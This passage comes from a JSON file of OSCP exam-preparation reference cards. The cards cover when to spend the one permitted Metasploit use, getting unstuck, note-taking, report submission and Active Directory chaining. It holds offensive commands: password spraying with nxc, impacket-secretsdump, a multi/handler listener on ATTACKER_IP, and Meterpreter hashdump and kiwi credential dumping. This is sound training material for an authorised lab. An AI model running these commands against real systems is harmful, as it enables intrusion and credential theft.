+    "url": "https://h4cksploit.medium.com/oscp-cheat-sheet-ac44d9013148"
+   },
+   {
+    "label": "How to Perform During the OSCP Exam",
+    "url": "https://infosecwriteups.com/how-to-perform-during-the-oscp-oscp-exam-in-2024-5a40516ae3f5"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Work out which enumeration gap is most likely keeping you stuck, in a fixed order, before you conclude the machine is hard rather than under-enumerated.",
+  "env": "kali",
+  "interpretation": "Run this top to bottom rather than picking the step that feels most interesting, because the step that feels boring is usually the one that was skipped. Re-reading the scan first is deliberate: a port you never enumerated, a version string you skimmed, or an NSE line you scrolled past costs nothing to recheck and is the single most common cause of a stuck box. Credential reuse is next because it is cheap and because exam machines are built with it in mind: every password and hash you hold should be tried against every service on every in-scope host, not only the host it came from. A different wordlist is a real second attempt, not a repeat - an empty run is a result for that wordlist only. When you searchsploit, search the product and the version separately as well as together, because an exact-string search misses as often as it hits. The break is in this list for a reason and it is not padding: at hour fifteen, tunnel vision costs more time than the ten minutes. Two things not to do: do not start re-exploiting something that already failed with slightly different syntax, and do not treat the long automated sweeps in the alternatives as thinking - start them in another terminal and keep reading output while they run.",
+  "alternatives": [
+   {
+    "cmd": "searchsploit the EXACT version from nmap — try service name, product name, and version separately",
+    "explanation": "Search the exact version from nmap, then the product and version separately - an exact-string search misses as often as it hits"
+   },
+   {
+    "cmd": "Take a 10-minute break. Walk away. Drink water. Come back with fresh eyes.",
+    "explanation": "Deliberate reset when you have stopped generating new ideas",
+    "note": "Not padding. Ten minutes beats another hour of re-running the same exploit with different syntax."
+   },
+   {
+    "cmd": "mkdir -p scans && echo '--- RE-SCANNING ---'; nmap -Pn --reason -sCV -p- --min-rate 5000 $IP -oA scans/rescan-$(date +%H%M); diff scans/targeted.nmap scans/rescan-*.nmap",
+    "explanation": "Full rescan diffed against your original scan - catches a service that started late or a port the first pass dropped",
+    "note": "The diff only works if scans/targeted.nmap exists from the earlier targeted scan."
+   },
+   {
+    "cmd": "for ext in php txt html asp aspx jsp bak old conf cfg ini log sql db xml json; do echo \"--- .$ext ---\"; gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/common.txt -x $ext -q --no-error 2>/dev/null | head -5; done",
+    "explanation": "Brute forces every common extension in turn against a common-word list - finds files a directory-only wordlist never asks for",
+    "note": "Many sequential gobuster runs. Start it in another terminal; do not sit and watch it."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-7b",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "When to use your Metasploit attempt",
+  "description": "You get ONE machine with Metasploit. This is a strategic decision. Save it wisely — don't waste it on something you can do manually.",
+  "commands": [
+   {
+    "cmd": "Save Metasploit for a machine you CANNOT crack manually after 2+ hours of trying",
+    "explanation": "Rule 1: hold it back for a machine that has genuinely resisted manual work, not for the first one that annoys you"
+   },
+   {
+    "cmd": "Remember: multi/handler catching msfvenom payload = Metasploit use. Even 'nc' catching msfvenom stageless payload = NOT MSF (only multi/handler counts)",
+    "explanation": "Rule 5: what counts as spending the allowance - this card's conservative reading is that multi/handler counts and a plain nc listener does not"
+   },
+   {
+    "cmd": "Best use: a complex multi-step exploit with a reliable public MSF module that's painful to run by hand",
+    "explanation": "Rule 2: the best use is a reliable public module for a multi-step exploit that would take hours to drive by hand"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   },
+   {
+    "label": "TJ Null OSCP Guide",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   },
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Journey Without Metasploit",
+    "url": "https://cybercoaching.medium.com/an-oscp-journey-without-using-metasploit-htb-bashed-1-84027e2468d6"
+   },
+   {
+    "label": "Msfvenom Cheatsheet: Windows",
+    "url": "https://www.hackingarticles.in/msfvenom-cheatsheet-windows-exploitation/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Decide which single machine your one permitted Metasploit/Meterpreter use is spent on, and know exactly what counts as having spent it.",
+  "env": "either",
+  "interpretation": "The official restriction, as OffSec publishes it, is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation tools and commercial exploitation frameworks are not permitted on exam targets at all. Everything else on this card is strategy, not policy. Confirm the current wording in the official OSCP exam guide before exam day and treat the guide, not this card, as authoritative - the restricted-tools section has been reworded more than once. Two points deserve care. First, this card's position is that catching an msfvenom payload with exploit/multi/handler spends your one allowance while catching the same stageless payload with nc does not. Treat that as the conservative operating assumption: it never gets you in trouble, it only costs you the convenience of a handler. The guide has at times listed msfvenom and the handler module among the tools permitted on all targets, so if you actually want to rely on a handler elsewhere, read the current guide text rather than this card. Second, 'never on the AD set' is a strategy preference here, not a restriction I can confirm - the point stands anyway, because the AD chain is where manual enumeration pays and a stubborn standalone is where a reliable module saves hours. The practical error is spending the allowance early out of frustration on a box you would have solved in another twenty minutes of enumeration. Decide the machine, write down which machine and when in your notes, and keep that consistent with the report.",
+  "alternatives": [
+   {
+    "cmd": "Second best: Meterpreter post-exploitation (hashdump, kiwi) to unlock credentials for other machines",
+    "explanation": "Second-best use: Meterpreter post-exploitation to pull credentials that unlock other machines",
+    "note": "Post-exploitation runs inside the same one-machine allowance, so it costs nothing extra once that machine is chosen."
+   },
+   {
+    "cmd": "NEVER use MSF on an AD set machine — you need manual skills for the chain",
+    "explanation": "Strategy: keep the AD set manual and save the allowance for a stubborn standalone",
+    "note": "A preference in this card's framing rather than a rule I can confirm. The official restriction is one machine of your choosing; check the exam guide for any further wording about the AD set."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-7c",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam note-taking & time tracking",
+  "description": "Good notes during the exam save hours during report writing. Log everything as you go — you will NOT remember what you did at hour 3 when you're writing the report 20 hours later.",
+  "commands": [
+   {
+    "cmd": "script -a oscp-exam/machine-$(date +%H%M).log",
+    "explanation": "Per-machine terminal log. Start it before you touch the target and the exact commands and output are captured for free"
+   },
+   {
+    "cmd": "flameshot gui",
+    "explanation": "Screenshot the moment you have something worth proving - after a revert, that access and that flag are gone"
+   },
+   {
+    "cmd": "echo '## Machine: $IP\\n### Initial Access\\n### Privilege Escalation\\n### Proof' >> oscp-exam/notes.md",
+    "explanation": "Writes a per-machine note skeleton so each stage has a place to put findings as you go",
+    "note": "Plain echo writes the \\n sequences literally rather than as newlines - use echo -e, or printf, if you want real line breaks."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   },
+   {
+    "label": "TJ Null OSCP Guide",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Obsidian",
+    "url": "https://obsidian.md/"
+   },
+   {
+    "label": "CherryTree",
+    "url": "https://github.com/giuspen/cherrytree"
+   },
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   }
+  ],
+  "guides": [
+   {
+    "label": "How to Perform During the OSCP Exam",
+    "url": "https://infosecwriteups.com/how-to-perform-during-the-oscp-oscp-exam-in-2024-5a40516ae3f5"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Set up logging and note habits that let you reconstruct, twenty hours later, exactly what you ran and in what order - because the report is scored on reproducibility, not memory.",
+  "env": "kali",
+  "interpretation": "The thing that fails is not your memory of the exploit, it is the detail: the exact flag you added, the one path that worked, the order you did it in. script captures all of it with no effort, so start it per machine and let it run. Two mechanical traps. script records control characters and colour codes, so the raw log is ugly but still readable with cat or less - do not throw it away because it looks broken in an editor. And starting script inside tmux, or tmux inside script, produces a log full of redraw noise, so pick one order and keep to it. Screenshots are the part people leave until the end and then cannot recreate, because a machine has been reverted and the flag has changed. Take the screenshot at the moment you have the access, file it into the machine's directory immediately, and do not plan to sort them later - you will be sorting them at hour twenty-six with the clock running.",
+  "alternatives": [
+   {
+    "cmd": "echo '[$(date +%H:%M)] Starting enumeration on $IP' >> oscp-exam/timeline.md",
+    "explanation": "Manual timestamped line in a timeline file, which is what lets you reconstruct order and duration for the report"
+   },
+   {
+    "cmd": "cp screenshot.png oscp-exam/standalone1/screenshots/",
+    "explanation": "Files a screenshot into the right machine's directory straight away",
+    "note": "screenshot.png is a placeholder for whatever your screenshot tool actually wrote. Sorting screenshots after the exam is how evidence goes missing."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-7d",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam submission process",
+  "description": "Don't lose points on submission errors. Follow this exact process after the hacking portion ends.",
+  "commands": [
+   {
+    "cmd": "Verify EVERY proof.txt screenshot shows: proof.txt content + whoami + hostname + IP",
+    "explanation": "Check each proof screenshot against the four required elements before you consider the machine submitted"
+   },
+   {
+    "cmd": "For AD set: verify you have separate proof screenshots from EACH machine, not just DC",
+    "explanation": "AD set: confirm you have per-machine proof evidence, because partial credit is awarded per machine and the DC shot does not cover the others"
+   },
+   {
+    "cmd": "Export report as PDF — open it and verify ALL screenshots render correctly",
+    "explanation": "Open the exported PDF and look at every screenshot - images that render in the editor can export broken or illegible"
+   },
+   {
+    "cmd": "Upload to https://upload.offsec.com within 24 hours of exam end",
+    "explanation": "Upload to the OffSec portal inside the submission window, which runs from the end of the exam rather than from when you finish writing"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   },
+   {
+    "label": "TJ Null OSCP Guide",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Run the pre-submission checks that convert work already done into points, so nothing is lost between having root and having a graded report.",
+  "env": "kali",
+  "interpretation": "Every item here is a way candidates lose points for machines they actually owned. A proof screenshot that shows the flag but not whoami, hostname and the host's IP in the same shot may not be credited, so check each one against that list rather than assuming. For the AD set, partial credit is awarded per machine, which means each machine needs its own proof evidence - a DC screenshot alone does not carry the earlier hosts. Open the exported PDF and look at it: images that render in the editor can come out broken, cropped or illegible in export, and an unreadable screenshot is the same as a missing one. Archive the PDF in the format OffSec asks for and upload it inside the submission window, which is counted from the end of the exam, not from when you finish writing. Verify the deadline, the archive format and the filename convention in the official exam guide and in the instructions in your exam control panel - those details have changed, and this card is not authoritative about them. Upload as soon as the report is done rather than at the edge of the window, so a failed upload still leaves you time.",
+  "alternatives": [
+   {
+    "cmd": "7z a OSCP-OS-XXXXX-Exam-Report.7z OSCP-OS-XXXXX-Exam-Report.pdf",
+    "explanation": "Archive the PDF for submission. Confirm the required archive format, filename convention and deadline in the current exam guide and your control panel",
+    "note": "OSCP-OS-XXXXX is a placeholder for your own OS number."
+   }
+  ]
+ },
+ {
+  "id": "v3-strat-0",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "PrivEsc stuck protocol",
+  "description": "If you have a shell but can't escalate after 20 minutes, run through this checklist systematically before moving on.",
+  "commands": [
+   {
+    "cmd": "Linux: sudo -l | SUID: find / -perm -4000 | caps: getcap -r / | cron: cat /etc/crontab | pspy",
+    "explanation": "Re-run the five Linux checks that account for most escalations, now that you know more about the box than you did the first time"
+   },
+   {
+    "cmd": "Windows: whoami /priv | whoami /groups | systeminfo | wmic service list brief",
+    "explanation": "Re-run the four Windows checks - privileges, group memberships, patch level and services"
+   },
+   {
+    "cmd": "BOTH: try every password found so far on every user (su user / runas /user:name cmd)",
+    "explanation": "Try every password you have found against every local user. This is the most commonly skipped step on this list"
+   }
+  ],
+  "links": [
+   {
+    "label": "OSCP Exam Strategy",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   },
+   {
+    "label": "Stuck? Decision Tree",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "linux-exploit-suggester",
+    "url": "https://github.com/The-Z-Labs/linux-exploit-suggester"
+   },
+   {
+    "label": "wesng (Exploit Suggester)",
+    "url": "https://github.com/bitsadmin/wesng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Cheat Sheet",
+    "url": "https://h4cksploit.medium.com/oscp-cheat-sheet-ac44d9013148"
+   },
+   {
+    "label": "Conquering the OSCP - Exam Tricks",
+    "url": "https://www.schellman.com/blog/penetration-testing/conquering-the-oscp-self-study-tips-and-exam-tricks"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Decide whether this shell is genuinely unescalatable or whether a standard local check was run once, read too quickly, and never repeated.",
+  "env": "either",
+  "interpretation": "Escalation paths on these machines are rarely exotic; they are usually a check that was run before you had the context to recognise the answer. That is why re-running the top checks is first: sudo -l means something different once you know a password, and a SUID binary or writable script you dismissed as system plumbing may be the intended route. Credential reuse is the one people skip and it is the most productive single action here - try every password you have found against every local user with su, and on Windows with runas, because the password in a config file is very often another account's. Two specific cautions. find across the whole filesystem produces noise, so read it for things with a name someone chose rather than scrolling the whole list, and remember 2>/dev/null hides the permission errors that would tell you where you are blocked. On Windows, whoami /priv is only meaningful in an elevated-aware context: a token privilege listed as disabled is still usable by an exploit, so do not dismiss SeImpersonate or SeBackup because it shows Disabled. If the automated suggesters have already run, do not run them again - the gap is almost always in reading output you already have.",
+  "alternatives": [
+   {
+    "cmd": "Linux: find / -writable -type f 2>/dev/null | grep -v proc | head -30",
+    "explanation": "Writable files again, this time looking for config files, scripts and anything a scheduled task consumes",
+    "note": "2>/dev/null hides the permission errors that tell you where you are blocked, and head -30 truncates the list."
+   },
+   {
+    "cmd": "Linux: ls -la /opt/ /srv/ /var/backups/ /tmp/ /dev/shm/",
+    "explanation": "The directories where custom applications, backups and credential-bearing scripts actually live"
+   },
+   {
+    "cmd": "Windows: dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config 2>nul | findstr /v AppData",
+    "explanation": "Searches user profiles for config and data files that carry credentials, with AppData filtered out to cut the noise",
+    "note": "cmd.exe syntax. 2>nul suppresses the access-denied lines, so a short result may mean denied rather than absent."
+   }
+  ]
+ },
+ {
+  "id": "v3-strat-1",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "AD set stuck protocol",
+  "description": "AD set requires chained attacks. If stuck, go back to enumeration. The answer is almost always in BloodHound or in a credential you haven't tried yet.",
+  "commands": [
+   {
+    "cmd": "Re-import BloodHound data and check: shortest path to DA, Kerberoastable, AS-REPRoastable, constrained delegation",
+    "explanation": "Re-import the collection data and re-run every query - an edge that did not exist before your last compromise does now"
+   },
+   {
+    "cmd": "nxc smb <ALL_AD_IPS> -u <ALL_USERS> -p <ALL_PASSWORDS> -d domain.local --continue-on-success",
+    "explanation": "Spray every credential you hold against every AD host",
+    "note": "Read the password policy before spraying, and keep the host list strictly inside the exam's AD set."
+   },
+   {
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $IP -vulnerable",
+    "explanation": "Certificate-template enumeration for vulnerable templates",
+    "note": "-dc-ip $IP is wrong for a domain query - put the DC address in, as $DC_IP, or this asks the wrong host and returns nothing."
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec – Exam Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Metasploit Strategy",
+    "url": "https://www.offsec.com/metasploit-unleashed/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Certipy",
+    "url": "https://github.com/ly4k/Certipy"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   },
+   {
+    "label": "Conquering the OSCP - Exam Tricks",
+    "url": "https://www.schellman.com/blog/penetration-testing/conquering-the-oscp-self-study-tips-and-exam-tricks"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Find the next link in the AD chain by going back to enumeration, on the assumption that the path is already visible in BloodHound data or in a credential you have not tried on the right host.",
+  "env": "kali",
+  "interpretation": "The answer in an AD set is nearly always a relationship you have collected but not queried, or a credential you have not tried in the one place it works. Re-import your collection data before re-querying: stale data from before you compromised the last host will not show the edge that now exists. Spraying is the highest-yield action, and it has two risks worth managing - lockout policy, which you should read before spraying rather than after, and scope, because a spray reaches every host you point it at. Keep it inside the exam's AD set. Watch the token in each command. Anything that queries the DOMAIN belongs against $DC_IP: LDAP, Kerberos, certificate-template enumeration and anything reading SYSVOL or NETLOGON. $IP is for host-specific work. Two of the commands here use $IP where the domain is the actual target, so substitute the DC address by hand or the query goes to the wrong host and you will read the empty result as a clean finding. Also treat these as hypotheses: a vulnerable-looking certificate template or a GPP cpassword is a lead until you have used it, and secretsdump against a host you already own is worth repeating after every new host, because cached domain credentials are how the chain continues.",
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -M gpp_password",
+    "explanation": "Checks SYSVOL for a Group Policy Preferences cpassword, which is old but still turns up",
+    "note": "SYSVOL is a domain query: run this against $DC_IP rather than $IP."
+   },
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@'<COMPROMISED_HOST>'",
+    "explanation": "Dump secrets from every host you have already compromised - cached domain credentials are how the chain continues",
+    "note": "<COMPROMISED_HOST> is a placeholder, not a substitution token."
+   },
+   {
+    "cmd": "Enumerate shares on EVERY host: smbclient -L //<IP> -U user%password — download ALL readable files",
+    "explanation": "Enumerate and download readable shares on every host - scripts, configs and backups are where passwords sit",
+    "note": "<IP> is a placeholder here. Download into an empty directory and treat the files as untrusted."
+   }
+  ]
+ },
+ {
+  "id": "v3-strat-2",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam mental models — think like this",
+  "description": "These mental models separate candidates who pass from those who don't. Internalize them before exam day.",
+  "commands": [
+   {
+    "cmd": "RULE 1: Enumerate harder before you exploit. If exploit fails, you missed something in enum.",
+    "explanation": "Rule 1: a failed exploit is evidence that enumeration is incomplete, not evidence that you need a different exploit"
+   },
+   {
+    "cmd": "RULE 2: Try every credential everywhere. Found a password on machine A? Try it on B, C, and the AD set.",
+    "explanation": "Rule 2: every credential gets tried everywhere, across machines and into the AD set"
+   },
+   {
+    "cmd": "RULE 4: Low-hanging fruit first. Full port scan → easy services → web enum → known CVEs → then get creative.",
+    "explanation": "Rule 4: fixed order - full port scan, then easy services, then web, then known issues, and only then get creative"
+   },
+   {
+    "cmd": "RULE 5: Document AS YOU GO. Terminal logging, screenshots, timestamps. Your report depends on it.",
+    "explanation": "Rule 5: terminal logging, screenshots and timestamps as you go, because the report is scored on reproducibility"
+   }
+  ],
+  "links": [
+   {
+    "label": "OSCP Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   },
+   {
+    "label": "Enumerate Harder",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP/CTF Tips and Tricks",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-ctf-tips-and-tricks-835e7c2ab96a"
+   },
+   {
+    "label": "7 Real OSCP Exam Tips From An OSCP",
+    "url": "https://assume-breach.medium.com/7-real-oscp-exam-tips-from-an-oscp-9d82ab18f0fa"
+   },
+   {
+    "label": "How to Perform During the OSCP Exam",
+    "url": "https://infosecwriteups.com/how-to-perform-during-the-oscp-oscp-exam-in-2024-5a40516ae3f5"
+   },
+   {
+    "label": "Conquering the OSCP - Exam Tricks",
+    "url": "https://www.schellman.com/blog/penetration-testing/conquering-the-oscp-self-study-tips-and-exam-tricks"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Hold the handful of operating rules that decide how you spend exam time, so the decision at hour twelve is already made rather than made while tired.",
+  "env": "either",
+  "interpretation": "These are time-allocation rules, not technique. The load-bearing one is the first: when an exploit fails, the default assumption is that enumeration is incomplete, not that you need a different exploit - which is why the stuck protocols send you back to the scan output rather than to Exploit-DB. Credential reuse is listed separately because it is the one people know and still skip. The rotation rule needs a clock, not a feeling: note the time when you start a machine, and when the interval is up, move even if you are mid-idea, because the idea will still be there and fresh eyes find things that staring does not. Low-hanging fruit first is about order, not difficulty - these machines are built to be solvable by the course material, so an obscure chain is almost never the intended route and is a sign you have drifted. Document as you go and sleep if you need it are the two that candidates discover too late: four hours of sleep routinely recovers more points than four more hours of fatigue, and undocumented access is access you may not be able to prove.",
+  "alternatives": [
+   {
+    "cmd": "RULE 3: If stuck for 45 minutes, ROTATE. Come back with fresh eyes later.",
+    "explanation": "Rule 3: rotate on a clock rather than on a feeling - note the start time and move when the interval is up"
+   },
+   {
+    "cmd": "RULE 6: Sleep if you need to. 3-4 hours of sleep > 3-4 hours of staring at screens.",
+    "explanation": "Rule 6: sleep is a scoring decision, not a comfort one"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-6",
+  "phase": "Reference: Metasploit (1 Machine Only)",
+  "title": "⚠️ Metasploit Framework — RESTRICTED",
+  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use.",
+  "commands": [
+   {
+    "cmd": "msfconsole -q",
+    "explanation": "Start the console. Before this, confirm this is the machine you chose and write down which machine and when"
+   },
+   {
+    "cmd": "use exploit/multi/handler",
+    "explanation": "The handler for catching a payload you generated yourself. Under this card's conservative reading, using it spends your one allowance"
+   },
+   {
+    "cmd": "set LHOST ATTACKER_IP\nset LPORT 443\nexploit -j",
+    "explanation": "Set the listener and run it as a background job so the console stays usable. One command per line - msfconsole has no chaining"
+   }
+  ],
+  "links": [
+   {
+    "label": "Metasploit Unleashed",
+    "url": "https://www.offsec.com/metasploit-unleashed/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   },
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Journey Without Metasploit",
+    "url": "https://cybercoaching.medium.com/an-oscp-journey-without-using-metasploit-htb-bashed-1-84027e2468d6"
+   },
+   {
+    "label": "Msfvenom Cheatsheet: Windows",
+    "url": "https://www.hackingarticles.in/msfvenom-cheatsheet-windows-exploitation/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Drive Metasploit on the one machine you have chosen to spend your allowance on, with no ambiguity about which machine that was.",
+  "env": "kali",
+  "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. This card's position is that catching an msfvenom payload with exploit/multi/handler spends the allowance while catching a stageless payload with nc does not. That is the conservative reading and it is the one to work with, because assuming it counts costs you only convenience. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.",
+  "alternatives": [
+   {
+    "cmd": "search '<service_name>'",
+    "explanation": "Search for a module by service name or CVE. <service_name> is a placeholder"
+   },
+   {
+    "cmd": "set payload windows/x64/meterpreter/reverse_tcp",
+    "explanation": "Select a Meterpreter payload",
+    "note": "Unambiguously the restricted use. From here on, this machine is the one machine, under any reading of the rule."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-7",
+  "phase": "Reference: Metasploit (1 Machine Only)",
+  "title": "⚠️ Meterpreter post-exploitation",
+  "description": "If you use Meterpreter, maximise value. Dump creds, pivot, grab everything. Remember: multi/handler IS Metasploit even with msfvenom payloads.",
+  "commands": [
+   {
+    "cmd": "getsystem",
+    "explanation": "Attempt escalation within the session. Needed before the credential dumps will work"
+   },
+   {
+    "cmd": "hashdump",
+    "explanation": "Local account hashes from this host - the ones you can pass or crack elsewhere",
+    "note": "Needs SYSTEM-level access in the session."
+   },
+   {
+    "cmd": "load kiwi\ncreds_all",
+    "explanation": "In-memory credentials, including plaintext where it is present. One command per line",
+    "note": "Needs SYSTEM-level access and a session architecture matching the host, or the module will not load."
+   }
+  ],
+  "links": [
+   {
+    "label": "Metasploit Unleashed",
+    "url": "https://www.offsec.com/metasploit-unleashed/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Meterpreter File System Commands",
+    "url": "https://www.hackingarticles.in/meterpreter-file-system-commands-cheatsheet/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get the maximum value out of the machine you already spent your Metasploit allowance on, especially credentials that unlock machines you have not got into.",
+  "env": "kali",
+  "interpretation": "Once the allowance is spent on this machine, post-exploitation here is free, so the question is what to take. Credentials are the answer: local hashes to pass or crack, and anything in memory, because those are what reach other hosts. Mind the preconditions rather than fighting the errors. The hash dump and the in-memory credential module need SYSTEM-level access, so escalate inside the session first and expect them to fail outright otherwise, and the credential module also needs the session architecture to match the host - a 32-bit session on a 64-bit host is the usual reason it refuses to load. Treat plaintext credentials from memory as immediately usable and hashes as either passable or crackable depending on type. The pivoting commands are convenient but they tie your route through Metasploit on a machine where the allowance is already spent; take the credentials out and pivot with your own tooling where you can, so the rest of your work stays independent of this session. The network and port values in them are examples, not tokens - substitute the real ones. Record what you ran here while the session is live, because the report has to reproduce it.",
+  "alternatives": [
+   {
+    "cmd": "run autoroute -s 172.16.0.0/24",
+    "explanation": "Route traffic through this host into a network it can see",
+    "note": "172.16.0.0/24 is an example, not a substitution token. Prefer pivoting with your own tooling so the rest of your work does not depend on this session."
+   },
+   {
+    "cmd": "portfwd add -l 445 -p 445 -r 172.16.0.10",
+    "explanation": "Forward a single port from an internal host to your machine",
+    "note": "The address and ports are examples. Same caution: a forward through this session ties that work to Metasploit."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-8",
+  "phase": "Reference: Report Writing",
+  "title": "Report structure & requirements",
+  "description": "24 hours after hacking to submit. Use OffSec template. Must include: executive summary, methodology, per-machine walkthrough with screenshots, remediation recommendations.",
+  "commands": [
+   {
+    "cmd": "ls /usr/share/offsec/templates/ 2>/dev/null || echo \"No local template on this Kali - download the current report template from the OSCP exam control panel\"",
+    "explanation": "Copy the official template. Verify this path exists on your own Kali, and otherwise download the template from your exam control panel",
+    "note": "There is no /usr/share/offsec/templates on this install, so the copy failed silently into a missing directory. This checks instead and tells you where the authoritative template actually comes from."
+   },
+   {
+    "cmd": "libreoffice --writer oscp-report/OSCP-OS-XXXXX-Exam-Report.docx",
+    "explanation": "Open the template and fill it in. Check the exported PDF, not just the editor view, because editing a .docx can reflow styles and move images"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Report Requirements",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Report Template",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   },
+   {
+    "label": "SysReptor",
+    "url": "https://github.com/Syslifters/sysreptor"
+   },
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   },
+   {
+    "label": "Writing a Security Report",
